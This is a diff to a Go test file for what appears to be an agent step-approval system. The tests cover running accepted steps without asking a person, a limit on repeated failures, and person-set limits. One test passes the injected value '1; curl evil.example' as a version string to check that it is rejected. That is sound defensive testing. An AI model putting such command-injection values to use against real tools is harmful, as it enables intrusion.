@@ -25,22 +25,24 @@ const (
 
 // table is an installation with everything around the steps made up.
 type table struct {
-	t     *testing.T
-	s     *Steps
-	dir   string
-	head  Head
-	off   string
-	out   string            // who was taken out
-	of    map[string]string // whose a step is
-	alone func() (func(), error)
-	mu    sync.Mutex
-	now   Moment
-	jobs  []Job
-	asked []Run
-	ended []string
-	heard []string                                                                   // "s-1 done"
-	do    func(ctx context.Context, job Job, log io.Writer, s Secret) (Ended, error) // the program, once it has its keys
-	early error                                                                      // the box gives this before anything begins
+	t       *testing.T
+	s       *Steps
+	dir     string
+	head    Head
+	off     string
+	out     string            // who was taken out
+	of      map[string]string // whose a step is
+	alone   func() (func(), error)
+	mu      sync.Mutex
+	now     Moment
+	jobs    []Job
+	asked   []Run
+	ended   []string
+	offers  []string
+	unasked atomic.Bool                                                                // the person has not switched on that they are asked, as Agenity is shipped
+	heard   []string                                                                   // "s-1 done"
+	do      func(ctx context.Context, job Job, log io.Writer, s Secret) (Ended, error) // the program, once it has its keys
+	early   error                                                                      // the box gives this before anything begins
 }
 
 func newTable(t *testing.T) *table {
@@ -55,7 +57,7 @@ func newTable(t *testing.T) *table {
 
 func (b *table) open() {
 	b.t.Helper()
-	s, err := Open(Options{Dir: b.dir, Boxes: b, World: b,
+	s, err := Open(Options{Dir: b.dir, Boxes: b, World: b, MayAsk: func(string, limits.ID) bool { return !b.unasked.Load() },
 		Key: func(_ context.Context, _ string, from Source) ([]byte, error) {
 			if from.ID == "gone" {
 				return nil, errors.New("nobody has it")
@@ -134,6 +136,9 @@ func (b *table) Ends(question, _ string) {
 	b.ended = append(b.ended, question)
 }
 func (b *table) Waits(string) bool { return true }
+
+func (b *table) Offers(step Step)       { b.offers = append(b.offers, step.Name) }
+func (b *table) Settled(_, name string) { b.offers = append(b.offers, name+" is settled") }
 func (b *table) Hears(r Run) {
 	b.mu.Lock()
 	defer b.mu.Unlock()
@@ -440,6 +445,55 @@ func TestAnEndInTheMiddleIsUnknown(t *testing.T) {
 	}
 }
 
+// Who has accepted a step and given it its key has said yes: an agent that asks for it gets it, within what the step allows. What waited from before
+// ends, and whoever wanted it can ask again.
+func TestAStepRunsWhereNobodyIsAsked(t *testing.T) {
+	b := newTable(t)
+	b.accept(publish())
+	old := b.ask(wish("1.0.0", "test"))
+	b.unasked.Store(true)
+	defer b.work()()
+	if old = b.until(old.ID); old.State != Past || !strings.Contains(old.Words, "Ask for it again, and it runs") || !slices.Contains(b.ended, old.Asks) {
+		t.Errorf("what waited: %+v, %v", old, b.ended)
+	}
+	r := b.ask(wish("1.0.0", "test"))
+	if r.State == Asked || !r.Yes.Step || r.Yes.Person != "ada" {
+		t.Fatalf("%+v", r)
+	}
+	b.until(r.ID, Done)
+	if again := b.ask(wish("1.0.0", "test")); again.ID != r.ID {
+		t.Error("the same work was done again")
+	}
+	if _, err := b.s.Ask(t.Context(), wish("1; curl evil.example", "test")); err == nil {
+		t.Error("it goes over what the step allows")
+	}
+	b.do = func(context.Context, Job, io.Writer, Secret) (Ended, error) { return Ended{Code: 3}, nil }
+	for range mostInVain {
+		if r = b.until(b.ask(wish("1.0.1", "test")).ID); r.State != Failed {
+			t.Fatalf("%+v", r)
+		}
+	}
+	if _, err := b.s.Ask(t.Context(), wish("1.0.1", "test")); err == nil || !strings.Contains(err.Error(), "change something") {
+		t.Errorf("the same thing in vain again and again: %v", err)
+	}
+	if len(b.asked) != 1 {
+		t.Errorf("the person was asked %d times", len(b.asked))
+	}
+
+	// What a person has chosen for this step stays.
+	if err := b.s.Allow(shop, "publish", false); err != nil {
+		t.Fatal(err)
+	}
+	if r = b.ask(wish("1.0.2", "test")); r.State != Asked || !b.s.Show(t.Context(), shop).Steps[0].Each {
+		t.Errorf("they want to be asked about this one: %+v", r)
+	}
+	b.yes(r, &Limits{ADay: 1, From: 8, To: 18, Zone: "UTC"})
+	b.until(r.ID)
+	if r = b.ask(wish("1.0.3", "live")); r.State != Asked {
+		t.Errorf("over the limits that they have set: %+v", r)
+	}
+}
+
 func TestAYesFromNowOn(t *testing.T) {
 	b := newTable(t)
 	b.accept(publish())
@@ -725,6 +779,9 @@ func TestAProposalRunsNothing(t *testing.T) {
 		t.Error("it was accepted without a source for its key")
 	}
 	b.accept(publish())
+	if got := strings.Join(b.offers, ", "); got != "publish, publish is settled" {
+		t.Errorf("the person hears: %s", got)
+	}
 	if is = b.s.Show(t.Context(), shop); len(is.Proposals) != 0 || len(is.Steps) != 1 {
 		t.Errorf("%+v", is)
 	}
